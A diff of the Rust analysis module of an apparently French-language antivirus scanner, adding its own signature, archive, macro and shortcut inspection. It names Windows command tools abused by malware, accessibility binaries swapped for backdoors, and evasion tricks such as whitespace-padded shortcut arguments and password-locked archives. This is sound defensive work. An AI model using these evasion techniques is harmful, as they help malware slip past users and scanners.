@@ -1,24 +1,31 @@
 //! L'analyse : où regarder, quoi ouvrir, comment conclure.
 //!
-//! Trois regards se complètent : le moteur de l'antivirus du PC sur le contenu de chaque
-//! fichier, nos indices sur ce qui cherche à tromper, et l'examen de tout ce qui se lance
-//! tout seul. Rien n'est modifié ici : l'analyse ne fait que lire.
+//! Le moteur est le nôtre. Chaque fichier ouvert passe devant les signatures (`sigs`), puis
+//! devant les marques (`marks`) et les indices (`clues`) qui reconnaissent un programme
+//! malveillant à ce qu'il sait faire, même inconnu. S'y ajoute l'examen de tout ce qui se
+//! lance tout seul. L'antivirus du PC n'est consulté qu'en deuxième avis, sur les seuls
+//! fichiers que nous signalons. Rien n'est modifié ici : l'analyse ne fait que lire.
+//!
+//! La vitesse vient de trois choses : n'ouvrir que ce qui peut porter du code, ne jamais
+//! rouvrir un fichier déjà jugé qui n'a pas changé, et ne dépendre de personne pour juger.
 
 use crate::base::{Bases, Root};
-use crate::clues::{self, Clue, Level, Sort, clue, trick};
+use crate::clues::{self, Body, Clue, Level, Sort, clue, trick};
 use crate::disk::{self, HIDDEN, REMOTE, SYSTEM, from_wide};
 use crate::engine::{Line, MOST, Verdict};
 use crate::files::Sha;
 use crate::format::{DAY, now};
-use crate::guard::{self, Shield, State};
+use crate::guard::{self, Shield};
 use crate::launch::{self, Entry, Origin};
+use crate::marks::{Hits, Kind};
 use crate::memo::Memo;
+use crate::sigs::{self, Known, Reader};
 use crate::system::{self, Drive, same};
 use crate::trust::{Sign, Trust, Trusts};
 use crate::vault::{self, Vault};
-use crate::{lnk, pe};
+use crate::{lnk, office, pe, zip};
 use std::collections::{HashMap, HashSet};
-use std::io::Read;
+use std::io::{Read, Seek, SeekFrom};
 use std::path::{Path, PathBuf};
 use std::sync::Mutex;
 use std::sync::atomic::{AtomicBool, AtomicU8, AtomicU32, AtomicU64, Ordering};
@@ -33,6 +40,21 @@ pub enum Plan {
     /// Tous les disques.
     Full,
     Folder(PathBuf),
+}
+
+/// Ce que l'utilisateur a réglé.
+#[derive(Clone, Copy, Debug, PartialEq, Eq)]
+pub struct Options {
+    /// Demander aussi son avis à l'antivirus du PC, sur les seuls fichiers que nous signalons.
+    pub second: bool,
+    /// Tout relire, même ce qui a déjà été vérifié et n'a pas changé depuis.
+    pub again: bool,
+}
+
+impl Default for Options {
+    fn default() -> Self {
+        Options { second: true, again: false }
+    }
 }
 
 /// Avancement, lu par l'interface pendant que l'analyse tourne.
@@ -69,7 +91,6 @@ impl Progress {
     }
 
     /// Le fichier sur lequel l'analyse attend depuis le plus longtemps : chemin, taille, secondes.
-    /// L'antivirus du PC relit en entier un gros fichier qu'il ne connaît pas encore : ça peut durer.
     pub fn slowest(&self) -> Option<(PathBuf, u64, f32)> {
         let busy = self.busy.lock().unwrap_or_else(|e| e.into_inner());
         busy.iter().min_by_key(|b| b.3).map(|b| (b.1.clone(), b.2, b.3.elapsed().as_secs_f32()))
@@ -191,10 +212,17 @@ pub struct Finding {
 pub struct Report {
     pub plan: Plan,
     pub shields: Vec<Shield>,
-    /// Nom de l'antivirus du PC.
+    /// Nombre de signatures chargées. Zéro : la liste n'a pas pu être lue.
+    pub signatures: usize,
+    /// Nom de l'antivirus du PC, à qui un deuxième avis est demandé.
     pub engine: String,
-    /// Son moteur a répondu pendant l'analyse.
-    pub engine_on: bool,
+    /// Le deuxième avis était demandé dans les réglages.
+    pub second: bool,
+    /// Fichiers que nous avons signalés et montrés à l'antivirus du PC, et combien il en a reconnus.
+    pub asked: u64,
+    pub agreed: u64,
+    /// L'antivirus du PC n'a pas répondu quand on lui a demandé son avis.
+    pub mute: bool,
     pub findings: Vec<Finding>,
     pub seen: u64,
     pub checked: u64,
@@ -204,9 +232,9 @@ pub struct Report {
     pub running: usize,
     /// Fichiers que Windows n'a pas laissé lire.
     pub unread: u64,
-    /// Fichiers sur lesquels le moteur n'a jamais répondu : jugés sur nos seuls indices.
+    /// Fichiers trop longs à passer devant les signatures : jugés sur nos seuls indices.
     pub slow: u64,
-    /// Fichiers déjà vérifiés, inchangés depuis, que l'analyse rapide n'a pas rouverts.
+    /// Fichiers déjà vérifiés, inchangés depuis, que l'analyse n'a pas rouverts.
     pub kept: u64,
     /// Éléments que l'utilisateur avait déclarés sûrs.
     pub ignored: u64,
@@ -222,10 +250,13 @@ impl Report {
 }
 
 /// Programmes d'accessibilité et de défense : en remplacer un ouvre une porte dérobée ou désarme le PC.
-const GATES: [&str; 14] = [
-    "sethc.exe", "utilman.exe", "osk.exe", "magnify.exe", "narrator.exe", "displayswitch.exe", "atbroker.exe", "msmpeng.exe", "mpcmdrun.exe", "securityhealthservice.exe",
-    "smartscreen.exe", "msascuil.exe", "mrt.exe", "regedit.exe",
-];
+fn gates() -> [&'static str; 14] {
+    use crate::word;
+    [
+        "sethc.exe", "utilman.exe", "osk.exe", "magnify.exe", "narrator.exe", "displayswitch.exe", "atbroker.exe", word!("msmpeng.exe"), word!("mpcmdrun.exe"),
+        word!("securityhealthservice.exe"), "smartscreen.exe", word!("msascuil.exe"), "mrt.exe", "regedit.exe",
+    ]
+}
 /// Outils de Windows qui exécutent ce qu'on leur donne.
 const RUNNERS: [&str; 12] = ["cmd", "powershell", "pwsh", "wscript", "cscript", "mshta", "rundll32", "regsvr32", "msiexec", "conhost", "forfiles", "certutil"];
 /// Dossiers des logiciels frères : même auteur, même installeur, pas de signature d'éditeur.
@@ -255,9 +286,16 @@ struct Seen<'a> {
 /// Ce qu'un fichier dit de lui-même, quel que soit ce qui le lance.
 #[derive(Clone)]
 struct Facts {
-    verdict: Verdict,
+    /// Ce que nos signatures ont reconnu.
+    known: Vec<Known>,
+    /// Le deuxième avis, s'il a été demandé.
+    second: Option<Verdict>,
     /// L'antivirus a refusé de laisser lire le fichier.
     blocked: bool,
+    /// Archive dont un des fichiers est reconnu pour de bon par une signature.
+    carries: bool,
+    /// Passé en entier devant les signatures.
+    whole: bool,
     clues: Vec<Clue>,
     sign: Option<Sign>,
     program: bool,
@@ -268,10 +306,31 @@ struct Facts {
     place: Place,
 }
 
-/// De quoi travailler pour un fil : sa ligne vers le moteur, son tampon de lecture.
+/// De quoi travailler pour un fil : son lecteur de signatures, ses tampons de lecture, et sa
+/// ligne vers l'antivirus du PC, ouverte seulement s'il faut un deuxième avis.
 struct Hand {
-    line: Line,
+    reader: Option<Reader>,
+    line: Option<Line>,
     data: Vec<u8>,
+    tail: Vec<u8>,
+}
+
+/// Ce qu'a donné l'examen d'un fichier.
+enum Look {
+    /// Pas pu le lire.
+    Unread,
+    /// Lu : ce n'est pas un fichier qui peut porter du code.
+    Nothing,
+    Facts(Facts),
+}
+
+impl Look {
+    fn facts(self) -> Option<Facts> {
+        match self {
+            Look::Facts(facts) => Some(facts),
+            _ => None,
+        }
+    }
 }
 
 /// Un fichier retenu pendant la lecture d'un dossier : nom, taille, attributs, date.
@@ -291,10 +350,23 @@ enum Job {
 
 /// Fichiers examinés d'une traite par un fil. Petit, pour qu'un gros dossier occupe tous les fils.
 const BATCH: usize = 8;
-/// Temps laissé au moteur pour un fichier. Large : une archive dense lui prend plus d'une minute.
-const PATIENCE: Duration = Duration::from_secs(120);
-/// Autant de fichiers de suite sans réponse : le moteur ne répond plus, on finit sans lui.
+/// Temps laissé à l'antivirus du PC pour donner son avis sur un fichier.
+const PATIENCE: Duration = Duration::from_secs(30);
+/// Autant de fichiers de suite sans réponse : il ne répond plus, on finit sans lui.
 const GONE: u32 = 3;
+/// Au-delà de `MOST`, la fin d'un fichier est lue aussi : c'est là que se rangent ce qu'un
+/// installeur transporte, la table d'un programme Python emballé et la liste d'une archive.
+const TAIL: usize = 4 << 20;
+/// Ce qu'on accepte de déballer, en mémoire, d'une seule archive.
+const INSIDE: usize = 64 << 20;
+/// Programmes, scripts, raccourcis et documents examinés dans une archive, et classes lues dans
+/// une archive Java.
+const CARRIED: usize = 24;
+const CLASSES: usize = 8000;
+/// Texte de macros lu dans un document.
+const MACROS: usize = 4 << 20;
+/// Images de disque : leurs fichiers y sont rangés tels quels.
+const IMAGES: [&str; 4] = ["iso", "img", "vhd", "vhdx"];
 
 struct Judge<'a> {
     bases: &'a Bases,
@@ -303,6 +375,7 @@ struct Judge<'a> {
     trusted: HashSet<String>,
     siblings: Vec<String>,
     antivirus: String,
+    options: Options,
     quick: bool,
     /// Le dossier a été choisi exprès : tout y est ouvert.
     chosen: bool,
@@ -314,18 +387,28 @@ struct Judge<'a> {
     ignored: AtomicU64,
     slow: AtomicU64,
     kept: AtomicU64,
+    asked: AtomicU64,
+    agreed: AtomicU64,
     memo: Memo,
-    /// Fichiers de suite restés sans réponse du moteur.
+    /// Fichiers de suite restés sans réponse de l'antivirus du PC.
     lost: AtomicU32,
     known: Mutex<HashMap<String, Option<Facts>>>,
     hands: Vec<Mutex<Option<Hand>>>,
 }
 
-/// Lit le début d'un fichier dans un tampon réutilisé.
-fn read(path: &Path, size: u64, most: usize, data: &mut Vec<u8>) -> std::io::Result<()> {
+/// Lit le début d'un fichier dans un tampon réutilisé et, s'il est trop gros pour être lu
+/// en entier, sa fin dans un second.
+fn read(path: &Path, size: u64, most: usize, data: &mut Vec<u8>, tail: &mut Vec<u8>) -> std::io::Result<()> {
     data.clear();
+    tail.clear();
     data.reserve((size as usize).min(most));
-    vault::open(path)?.take(most as u64).read_to_end(data).map(|_| ())
+    let mut file = vault::open(path)?;
+    (&mut file).take(most as u64).read_to_end(data)?;
+    if most == MOST && size > MOST as u64 {
+        file.seek(SeekFrom::Start(size.saturating_sub(TAIL as u64).max(MOST as u64)))?;
+        file.take(TAIL as u64).read_to_end(tail)?;
+    }
+    Ok(())
 }
 
 /// Texte d'un script, qu'il soit écrit sur un ou deux octets par lettre.
@@ -336,6 +419,52 @@ fn text(d: &[u8]) -> String {
     } else {
         String::from_utf8_lossy(d).into_owned()
     }
+}
+
+/// Met un indice au compte d'un fichier transporté dans une archive.
+fn inside(name: &str, c: Clue) -> Clue {
+    let mut text = c.text.chars();
+    let first: String = text.next().map(|f| f.to_lowercase().collect()).unwrap_or_default();
+    Clue { text: format!("Contient « {name} » : {first}{}", text.as_str()), ..c }
+}
+
+/// Ce que lance un raccourci. `came` : la phrase à dire s'il lance un outil de commande alors
+/// qu'il vient d'ailleurs (internet, une archive).
+fn link_clues(link: &lnk::Link, came: Option<&str>) -> Vec<Clue> {
+    let command = format!("\"{}\" {}", link.target, link.args);
+    let mut inside = clues::command(&command);
+    let runner = RUNNERS.contains(&clues::tool(&link.target).as_str());
+    if link.args.chars().filter(|c| c.is_whitespace()).count() >= 100 {
+        inside.push(trick(40, "Ses vrais arguments sont repoussés derrière des centaines d'espaces, pour ne pas apparaître dans ses propriétés"));
+    }
+    if let (true, Some(came)) = (runner, came) {
+        inside.push(clue(30, came));
+    }
+    if runner && link.minimized && !inside.is_empty() {
+        inside.push(clue(10, "S'ouvre réduit, pour que sa fenêtre ne se voie pas"));
+    }
+    // Un script d'installation peut télécharger et lancer ; un raccourci n'a aucune raison
+    // honnête de réunir autant de manœuvres. Là, elles comptent toutes comme des tromperies.
+    if runner && inside.iter().map(|c| c.weight).sum::<u32>() >= clues::SUSPECT {
+        inside.iter_mut().for_each(|c| c.trick = true);
+    }
+    inside
+}
+
+/// Ce que le texte des macros d'un document laisse voir.
+fn macro_clues(text: &[u8]) -> Vec<Clue> {
+    if text.is_empty() {
+        return Vec::new();
+    }
+    let mut out = clues::macros(&Hits::of(text));
+    // Les commandes qu'une macro passe à Windows se jugent comme celles d'un script. Les
+    // indices faibles sont laissés : une macro honnête écrit elle aussi lettre par lettre.
+    for c in clues::script(&String::from_utf8_lossy(&text[..text.len().min(2 << 20)])) {
+        if c.weight >= 30 && !out.iter().any(|o| o.text == c.text) {
+            out.push(c);
+        }
+    }
+    out
 }
 
 /// D'où Windows dit que le fichier vient : (venu d'internet, site).
@@ -375,14 +504,17 @@ impl Judge<'_> {
         self.siblings.iter().any(|s| k.starts_with(s.as_str()))
     }
 
-    /// Prête au fil `id` sa ligne vers le moteur et son tampon.
-    fn with<R>(&self, id: usize, work: impl FnOnce(&mut Line, &mut Vec<u8>) -> R) -> R {
+    /// Prête au fil `id` ses outils.
+    fn with<R>(&self, id: usize, work: impl FnOnce(&mut Hand) -> R) -> R {
         let mut slot = self.hands[id % self.hands.len()].lock().unwrap_or_else(|e| e.into_inner());
-        let hand = slot.get_or_insert_with(|| Hand { line: Line::open(self.bases.trial.is_some()), data: Vec::new() });
-        let out = work(&mut hand.line, &mut hand.data);
+        let hand = slot.get_or_insert_with(|| Hand { reader: Reader::open(), line: None, data: Vec::new(), tail: Vec::new() });
+        let out = work(hand);
         // Un très gros fichier ne doit pas laisser derrière lui un tampon géant.
         if hand.data.capacity() > 8 << 20 {
             hand.data = Vec::new();
+        }
+        if hand.tail.capacity() > 1 << 20 {
+            hand.tail = Vec::new();
         }
         out
     }
@@ -397,8 +529,11 @@ impl Judge<'_> {
         let fresh = !self.quick || recent;
         match clues::sort(&ext) {
             Sort::Program => true,
-            Sort::Script => ext != "js" || (place.delivered() && !modules),
+            // Les scripts de développeur traînent par milliers dans les dossiers de code : seuls
+            // ceux qui viennent d'arriver sont regardés.
+            Sort::Script => !clues::CODE.contains(&ext.as_str()) || (place.delivered() && !modules),
             Sort::Link => place.delivered(),
+            Sort::Page => place.delivered() && fresh && !modules,
             Sort::Archive | Sort::Office => match place {
                 _ if self.chosen => true,
                 p if p.delivered() => fresh,
@@ -411,62 +546,217 @@ impl Judge<'_> {
         }
     }
 
-    /// Demande son avis au moteur. `None` : l'analyse s'arrête, ou il n'a jamais répondu ;
-    /// `data` est alors vide.
-    fn ask(&self, line: &mut Line, data: &mut Vec<u8>, path: &Path) -> Option<Verdict> {
-        // Un moteur qui ne répond plus du tout n'est plus interrogé : on finit sur nos propres contrôles.
-        if self.lost.load(Ordering::Relaxed) >= GONE {
-            return Some(Verdict::Unknown);
+    /// Juge ce qu'une archive transporte, sans rien déballer sur le disque. Rend les indices, et
+    /// dit si un des fichiers transportés est reconnu pour de bon par une signature.
+    fn carried(&self, reader: &mut Option<Reader>, view: zip::View, ext: &str, place: Place, close: bool) -> (Vec<Clue>, bool) {
+        let Some(entries) = zip::list(view) else { return (Vec::new(), false) };
+        let mut out: Vec<Clue> = Vec::new();
+        let files: Vec<&zip::Entry> = entries.iter().filter(|e| !e.is_dir()).collect();
+        let named = |name: &str| files.iter().any(|e| e.name.eq_ignore_ascii_case(name));
+        let (document, java) = (named("[Content_Types].xml"), ext == "jar" || named("META-INF/MANIFEST.MF"));
+        if document {
+            // Document Office récent : ses macros sont rangées dans un fichier à part.
+            for e in files.iter().filter(|e| e.short().eq_ignore_ascii_case("vbaProject.bin")).take(2) {
+                if let Some(project) = zip::open(view, e, 16 << 20) {
+                    out.extend(macro_clues(&office::macros(&project, MACROS)));
+                }
+            }
+            return (out, false);
         }
+        if !java {
+            // Ce qui se lancerait d'un double-clic une fois l'archive ouverte.
+            let runs: Vec<&zip::Entry> = files.iter().copied().filter(|e| clues::opens(&clues::extension(e.short()))).collect();
+            if let Some((e, c)) = runs.iter().take(500).find_map(|e| clues::name(e.short()).into_iter().next().map(|c| (e, c))) {
+                out.push(inside(e.short(), c));
+            }
+            if place.delivered() || close {
+                if let Some(e) = runs.iter().find(|e| e.locked) {
+                    out.push(clue(30, format!("Protégée par un mot de passe, avec un programme dedans (« {} ») : aucun antivirus ne peut y regarder. C'est la forme habituelle des faux logiciels gratuits", e.short())));
+                }
+                if let ([e], 1..=3) = (runs.as_slice(), files.len()) {
+                    let what = match clues::sort(&clues::extension(e.short())) {
+                        Sort::Link => Some("raccourci"),
+                        Sort::Script => Some("script"),
+                        _ => None,
+                    };
+                    if let Some(what) = what {
+                        out.push(clue(35, format!("Ne contient qu'un {what} (« {} »), pas le document attendu : la forme habituelle d'un piège envoyé par message", e.short())));
+                    }
+                }
+            }
+        }
+        // Le contenu n'est déballé que là où n'importe quel programme peut écrire : ce qui est
+        // installé dans Windows ou « Program Files » n'est pas arrivé par un téléchargement.
+        if !(place.loose() || close) {
+            return (out, false);
+        }
+        let mut budget = INSIDE;
+        let mut sure = false;
+        // Les programmes d'abord, puis les scripts, puis les raccourcis et les documents à macro :
+        // ce qu'une archive piégée transporte le plus souvent. Les scripts de développeur (.js,
+        // .py) seulement dans une petite archive : un site web en transporte des milliers.
+        let wanted = |e: &&zip::Entry, turn: u8| {
+            let ext = clues::extension(e.short());
+            match clues::sort(&ext) {
+                Sort::Program => turn == 0,
+                Sort::Script => turn == 1 && (!clues::CODE.contains(&ext.as_str()) || files.len() <= 20),
+                Sort::Link => turn == 2,
+                Sort::Office => turn == 2 && ext != "pdf",
+                _ => false,
+            }
+        };
+        let chosen: Vec<&zip::Entry> = (0..3u8).flat_map(|turn| files.iter().filter(move |e| wanted(e, turn))).copied().take(CARRIED).collect();
+        // Un seul fichier transporté est retenu, le pire : additionner les petits indices de
+        // dix programmes honnêtes ferait une fausse alerte.
+        let mut worst: (u32, Vec<Clue>, &str) = (0, Vec::new(), "");
+        for e in chosen {
+            if budget == 0 || self.stopped() {
+                break;
+            }
+            let Some(data) = zip::open(view, e, MOST.min(budget)) else { continue };
+            budget -= data.len().min(budget);
+            self.progress.bytes.fetch_add(data.len() as u64, Ordering::Relaxed);
+            let sort = clues::sort(&clues::extension(e.short()));
+            let mut found = Vec::new();
+            // Les signatures valent pour tout ce qui est déballé, programme ou non.
+            if let Some(Some(known)) = reader.as_mut().map(|r| r.read(&data)) {
+                sure |= known.iter().any(Known::deadly);
+                found.extend(known.iter().map(|k| clues::known(k, true)));
+            }
+            if pe::is_program(&data) || sort == Sort::Program {
+                let parsed = pe::parse(&data, e.size);
+                if let Some(parsed) = &parsed {
+                    found.extend(clues::program(parsed, e.size));
+                }
+                found.extend(clues::content(&Hits::of(&data), Body::Program { dotnet: parsed.is_some_and(|p| p.dotnet) }));
+            } else if sort == Sort::Link {
+                if let Some(link) = lnk::parse(&data) {
+                    found.extend(link_clues(&link, Some("Raccourci rangé dans une archive, qui lance un outil de commande au lieu d'ouvrir un document")));
+                }
+            } else if sort == Sort::Office {
+                // Document récent : une archive dans l'archive, avec ses macros dans un fichier à part.
+                let project = data.starts_with(b"PK\x03\x04").then(|| zip::View::whole(&data)).and_then(|doc| {
+                    let all = zip::list(doc)?;
+                    let part = all.iter().find(|p| p.short().eq_ignore_ascii_case("vbaProject.bin"))?;
+                    zip::open(doc, part, 16 << 20)
+                });
+                found.extend(macro_clues(&office::macros(project.as_deref().unwrap_or(&data), MACROS)));
+                found.extend(clues::content(&Hits::of(&data), Body::Document));
+            } else {
+                found.extend(clues::script(&text(&data)));
+                found.extend(clues::content(&Hits::of(&data), Body::Script));
+            }
+            // Un programme déballé n'a pas de signature d'éditeur à montrer : il lui faut plus
+            // d'indices qu'à un raccourci ou un document pour être signalé.
+            let floor = if matches!(sort, Sort::Link | Sort::Office) { clues::CHECK } else { clues::SUSPECT };
+            let weight = clues::rate(&found, Trust::Unsigned);
+            if weight >= floor && weight > worst.0 {
+                worst = (weight, found, e.short());
+            }
+        }
+        out.extend(worst.1.into_iter().map(|c| inside(worst.2, c)));
+        if java {
+            // Le code d'une archive Java : toutes ses classes, lues comme un seul programme.
+            let mut hits = Hits::default();
+            for e in files.iter().filter(|e| e.name.ends_with(".class")).take(CLASSES) {
+                if budget == 0 || self.stopped() {
+                    break;
+                }
+                if let Some(data) = zip::open(view, e, (4 << 20).min(budget)) {
+                    budget -= data.len().min(budget);
+                    hits.read(&data);
+                }
+            }
+            out.extend(clues::content(&hits, Body::Classes));
+        }
+        (out, sure)
+    }
+
+    /// Demande un deuxième avis à l'antivirus du PC. `None` : pas demandé, analyse arrêtée,
+    /// ou il n'a pas répondu ; dans ce dernier cas `data` est vide.
+    fn ask(&self, line: &mut Option<Line>, data: &mut Vec<u8>, path: &Path) -> Option<Verdict> {
+        // S'il ne répond plus du tout, on ne l'attend plus.
+        if !self.options.second || self.stopped() || self.lost.load(Ordering::Relaxed) >= GONE {
+            return None;
+        }
+        let line = line.get_or_insert_with(|| Line::open(self.bases.trial.is_some()));
         let verdict = line.check(data, path, self.patience, self.stop);
         match verdict {
-            Some(_) => self.lost.store(0, Ordering::Relaxed),
+            Some(v) => {
+                self.lost.store(0, Ordering::Relaxed);
+                self.asked.fetch_add(1, Ordering::Relaxed);
+                if v == Verdict::Bad {
+                    self.agreed.fetch_add(1, Ordering::Relaxed);
+                }
+            }
             None if self.stopped() => {}
             None => {
                 self.lost.fetch_add(1, Ordering::Relaxed);
-                self.slow.fetch_add(1, Ordering::Relaxed);
             }
         }
-        verdict
+        verdict.filter(|v| *v != Verdict::Unknown)
     }
 
-    /// Lit un fichier, le montre au moteur et relève ses indices. `close` : regardé de près,
-    /// parce qu'il se lance tout seul ou tourne en ce moment.
-    fn facts(&self, line: &mut Line, f: &Seen, data: &mut Vec<u8>, close: bool) -> Option<Facts> {
-        let name = f.path.file_name()?.to_string_lossy().into_owned();
+    /// Examine un fichier, sans qu'un fichier tordu puisse arrêter l'analyse : un virus est
+    /// souvent un fichier abîmé exprès. Si sa lecture fait planter un de nos lecteurs, il est
+    /// compté comme illisible et l'analyse continue.
+    fn facts(&self, hand: &mut Hand, f: &Seen, close: bool) -> Look {
+        match std::panic::catch_unwind(std::panic::AssertUnwindSafe(|| self.examine(hand, f, close))) {
+            Ok(look) => look,
+            Err(_) => {
+                // Les outils de ce fil sont peut-être restés dans un drôle d'état : on les refait.
+                *hand = Hand { reader: Reader::open(), line: None, data: Vec::new(), tail: Vec::new() };
+                self.unread.fetch_add(1, Ordering::Relaxed);
+                Look::Unread
+            }
+        }
+    }
+
+    /// Lit un fichier, y cherche signatures et marques, relève ses indices. `close` : regardé
+    /// de près, parce qu'il se lance tout seul ou tourne en ce moment.
+    fn examine(&self, hand: &mut Hand, f: &Seen, close: bool) -> Look {
+        let Some(name) = f.path.file_name().map(|n| n.to_string_lossy().into_owned()) else { return Look::Unread };
         let ext = clues::extension(&name);
+        #[cfg(test)]
+        assert!(name != "lecteur-plante.exe", "essai : un fichier qui fait planter la lecture");
         let sort = clues::sort(&ext);
-        let mut facts = Facts { verdict: Verdict::Unknown, blocked: false, clues: Vec::new(), sign: None, program: false, sha: String::new(), source: String::new(), size: f.size, modified: f.modified, place: f.place };
+        let mut facts = Facts { known: Vec::new(), second: None, blocked: false, carries: false, whole: true, clues: Vec::new(), sign: None, program: false, sha: String::new(), source: String::new(), size: f.size, modified: f.modified, place: f.place };
         let sniff = !close && matches!(sort, Sort::Plain | Sort::Other);
         let _busy = self.progress.enter(f.path, f.size);
-        let mut got = read(f.path, f.size, if sniff { 4096 } else { MOST }, data);
+        let Hand { reader, line, data, tail } = hand;
+        let mut got = read(f.path, f.size, if sniff { 4096 } else { MOST }, data, tail);
         if got.is_ok() && sniff {
             if !pe::is_program(data) {
-                return None;
+                return Look::Nothing;
             }
-            got = read(f.path, f.size, MOST, data);
+            got = read(f.path, f.size, MOST, data, tail);
         }
         if let Err(e) = got {
             // 225 et 226 : l'antivirus du PC connaît ce fichier et interdit de l'ouvrir.
             if matches!(e.raw_os_error(), Some(225) | Some(226)) {
                 facts.blocked = true;
-                facts.verdict = Verdict::Bad;
-                return Some(facts);
+                return Look::Facts(facts);
             }
             self.unread.fetch_add(1, Ordering::Relaxed);
-            return None;
+            return Look::Unread;
         }
         self.progress.checked.fetch_add(1, Ordering::Relaxed);
-        self.progress.bytes.fetch_add(data.len() as u64, Ordering::Relaxed);
-        facts.verdict = match self.ask(line, data, f.path) {
-            Some(verdict) => verdict,
-            None if self.stopped() => return None,
-            // Resté sans réponse : le fichier est relu, pour nos propres contrôles.
-            None => {
-                read(f.path, f.size, MOST, data).ok()?;
-                Verdict::Unknown
+        self.progress.bytes.fetch_add((data.len() + tail.len()) as u64, Ordering::Relaxed);
+        // Les signatures : ce que les chercheurs connaissent déjà.
+        match reader.as_mut().map(|r| r.read(data)) {
+            Some(Some(known)) => facts.known = known,
+            Some(None) => {
+                self.slow.fetch_add(1, Ordering::Relaxed);
+                facts.whole = false;
             }
-        };
+            None => facts.whole = false,
+        }
+        if self.stopped() {
+            return Look::Unread;
+        }
+        // Les marques : ce que le contenu laisse voir de ce qu'il sait faire.
+        let mut hits = Hits::of(data);
+        hits.read(tail);
         let is_pe = pe::is_program(data);
         facts.program = sort == Sort::Program || is_pe;
         let mut found = clues::name(&name);
@@ -474,42 +764,70 @@ impl Judge<'_> {
         if is_pe && sort != Sort::Program && ext != "tmp" && sort != Sort::Other {
             found.push(trick(55, format!("C'est un programme, caché derrière une extension de fichier ordinaire (.{ext})")));
         }
+        // Les logiciels frères ne sont épargnés que des indices les plus faibles.
+        let sibling = self.sibling(f.path);
+        // Lancé comme une commande sans en porter l'extension : c'est un script déguisé.
+        let disguised = close && !is_pe && matches!(sort, Sort::Plain | Sort::Other);
+        let mut body = match sort {
+            Sort::Script => Body::Script,
+            Sort::Office => Body::Document,
+            Sort::Page => Body::Page,
+            _ if disguised => Body::Script,
+            _ => Body::Other,
+        };
         if facts.program {
-            if let Some(parsed) = pe::parse(data, f.size) {
-                found.extend(clues::program(&parsed, f.size).into_iter().filter(|c| c.weight > 12 || !self.sibling(f.path)));
+            let parsed = pe::parse(data, f.size);
+            body = Body::Program { dotnet: parsed.as_ref().is_some_and(|p| p.dotnet) };
+            if let Some(parsed) = parsed {
+                found.extend(clues::program(&parsed, f.size).into_iter().filter(|c| c.weight > 12 || !sibling));
             }
             if hidden && f.place.loose() {
                 found.push(clue(25, "Caché comme un fichier de Windows, alors qu'il n'en est pas un"));
             }
         }
+        // Images natives de .NET : des copies, compilées par Windows, de programmes jugés ailleurs.
+        let low = name.to_lowercase();
+        let image = f.place == Place::Windows && (low.ends_with(".ni.dll") || low.ends_with(".ni.exe"));
+        if !image {
+            found.extend(clues::content(&hits, body).into_iter().filter(|c| c.weight > 12 || !sibling));
+        }
         if (facts.program || sort == Sort::Script) && clues::RARE.contains(&ext.as_str()) && matches!(f.place, Place::Delivery | Place::Temp | Place::Bin) {
             found.push(clue(25, format!("Type de fichier (.{ext}) rare chez les logiciels honnêtes, courant dans les pièges")));
         }
-        if sort == Sort::Script && !is_pe && (close || f.place.loose()) {
-            found.extend(clues::script(&text(data)));
+        if (sort == Sort::Script || disguised) && !is_pe && (close || f.place.loose()) {
+            let mut inside = clues::script(&text(data));
+            // Un script d'installation rangé avec son logiciel télécharge et lance, lui aussi. Ce
+            // qui n'est pas une tromperie ne pèse tout son poids que là où les fichiers arrivent,
+            // ou quand le script se lance tout seul.
+            if !close && !f.place.delivered() {
+                inside.iter_mut().filter(|c| !c.trick).for_each(|c| c.weight /= 2);
+            }
+            found.extend(inside);
         }
         if sort == Sort::Link
             && let Some(link) = lnk::parse(data)
         {
-            let command = format!("\"{}\" {}", link.target, link.args);
-            let mut inside = clues::command(&command);
-            let runner = RUNNERS.contains(&clues::tool(&link.target).as_str());
-            if link.args.chars().filter(|c| c.is_whitespace()).count() >= 100 {
-                inside.push(trick(40, "Ses vrais arguments sont repoussés derrière des centaines d'espaces, pour ne pas apparaître dans ses propriétés"));
+            let came = zone(f.path).0.then_some("Raccourci venu d'internet qui lance un outil de commande au lieu d'ouvrir un document");
+            found.extend(link_clues(&link, came));
+        }
+        // Une archive, un document, une image de disque : ce qu'ils transportent se juge avant
+        // d'être déballé.
+        if !is_pe && matches!(sort, Sort::Archive | Sort::Office) {
+            if data.starts_with(b"PK\x03\x04") {
+                let (carried, sure) = self.carried(reader, zip::View { head: &data[..], tail: &tail[..], size: f.size }, &ext, f.place, close);
+                facts.carries = sure;
+                found.extend(carried);
+            } else if sort == Sort::Office {
+                found.extend(macro_clues(&office::macros(data, MACROS)));
+            } else if IMAGES.contains(&ext.as_str()) && hits.programs >= 1 && hits.has(Kind::LnkIn) && f.size < 256 << 20 && (f.place.delivered() || close) {
+                found.push(clue(50, "Image de disque qui contient un raccourci et un programme : la forme d'un piège, pas celle d'un vrai disque"));
             }
-            if runner && zone(f.path).0 {
-                inside.push(clue(30, "Raccourci venu d'internet qui lance un outil de commande au lieu d'ouvrir un document"));
-            }
-            if runner && link.minimized && !inside.is_empty() {
-                inside.push(clue(10, "S'ouvre réduit, pour que sa fenêtre ne se voie pas"));
-            }
-            found.extend(inside);
         }
         // La signature coûte cher à vérifier : seulement quand elle peut changer la conclusion.
         let weight: u32 = found.iter().map(|c| c.weight).sum();
         let named = facts.program && (close || f.place != Place::Other && f.place.loose());
         let stolen = if named && f.place != Place::Windows { clues::masquerade(&name) } else { None };
-        if facts.program && (close || weight > 0 || stolen.is_some() || facts.verdict == Verdict::Bad) {
+        if facts.program && (close || weight > 0 || stolen.is_some() || !facts.known.is_empty()) {
             let sign = self.trusts.of(f.path);
             match sign.trust {
                 Trust::Broken => found.push(clue(40, format!("A été modifié après avoir été signé par {}", if sign.maker.is_empty() { "son éditeur" } else { &sign.maker }))),
@@ -523,24 +841,54 @@ impl Judge<'_> {
                 found.push(clue(30, "Se dit de Microsoft, mais ne porte pas sa signature"));
             }
             if !sign.good() && !close && weight >= 20 && f.place.loose() {
-                found.push(clue(10, "Aucune signature d'éditeur reconnue"));
+                // Là où les fichiers arrivent, un programme sans éditeur connu mérite plus de méfiance
+                // qu'un logiciel installé depuis longtemps.
+                found.push(clue(if f.place.delivered() { 10 } else { 5 }, "Aucune signature d'éditeur reconnue"));
             }
             facts.sign = Some(sign);
         }
-        if facts.verdict == Verdict::Bad || !found.is_empty() {
-            facts.sha = if data.len() as u64 >= f.size { sha_of(data) } else { vault::sha256(f.path).unwrap_or_default() };
+        // Ce que les signatures ont reconnu devient un indice comme les autres. Un fichier que
